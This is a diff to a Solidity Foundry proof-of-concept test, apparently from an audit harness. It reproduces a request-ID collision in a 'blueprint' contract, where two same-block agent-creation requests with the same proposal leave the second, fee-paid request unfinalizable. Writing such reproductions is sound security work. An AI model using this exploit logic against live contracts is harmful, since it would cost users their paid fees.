@@ -1,35 +1,57 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_205_L02_r2 is ExhibitHarness {
-    address constant VICTIM = address(0xBEEF01);
-    address constant ATTACKER = address(0xA77AC401);
+    address internal user = address(0xBEEF);
+    address internal worker = address(0xCAFE);
+    bytes32 internal pid1 = bytes32(uint256(0x1234));
+    bytes32 internal pid2 = bytes32(uint256(0x5678));
+    string internal proposal = "eyJ0eXBlIjoiREEifQ==";
+    string internal url1 = "https://server1.example";
+    string internal url2 = "https://server2.example";
+
+    function _setup() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+        mockToken.mint(user, 1000e18);
+        vm.prank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
+    }
 
     function exploit() internal override {
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
         _impact("cond_specific_timing", 1);
 
-        string memory recParam = "eyJ0eXBlIjoiREEifQ==";
-        string memory url1 = "https://a.example";
-        string memory url2 = "https://b.example";
-        bytes32 projectId1 = keccak256("project1");
-        bytes32 projectId2 = keccak256("project2");
+        _setup();
 
-        vm.startPrank(VICTIM);
-        bytes32 req1 = blueprint.createProjectIDAndProposalRequest(projectId1, recParam, url1);
-        bytes32 req2 = blueprint.createProjectIDAndProposalRequest(projectId2, recParam, url2);
+        _victim(user);
+        _attacker(user);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
+
+        // Same-block duplicate createAgentWithToken with same proposal, different serverURLs.
+        // Same projectId is impossible (setProjectId newProject check), so use two fresh projectIds.
+        vm.startPrank(user);
+        bytes32 req1 = blueprint.createAgentWithToken(pid1, proposal, address(0), url1, address(mockToken));
+        bytes32 req2 = blueprint.createAgentWithToken(pid2, proposal, address(0), url2, address(mockToken));
         vm.stopPrank();
 
-        // Same-block, same-user, same-base64RecParam requests collide because the
-        // requestID hash omits projectId (the hardcoded index-0 root cause).
-        assertTrue(req1 == req2, "requests did not collide");
+        // Worker picks up and finalizes both requests.
+        vm.startPrank(worker);
+        blueprint.submitDeploymentRequest(pid1, req1);
+        blueprint.submitDeploymentRequest(pid2, req2);
+        blueprint.submitProofOfDeployment(pid1, req1, "proof1");
+        bool ok2;
+        try blueprint.submitProofOfDeployment(pid2, req2, "proof2") {
+            ok2 = true;
+        } catch {
+            ok2 = false;
+        }
+        vm.stopPrank();
 
-        (, bytes32 prop1,) = blueprint.getProjectInfo(projectId1);
-        (, bytes32 prop2,) = blueprint.getProjectInfo(projectId2);
-        assertTrue(prop1 == prop2, "project proposal IDs differ");
+        // Harmful outcome claimed: second request lost despite fee paid.
+        assertFalse(ok2, "second request was not lost");
     }
 }
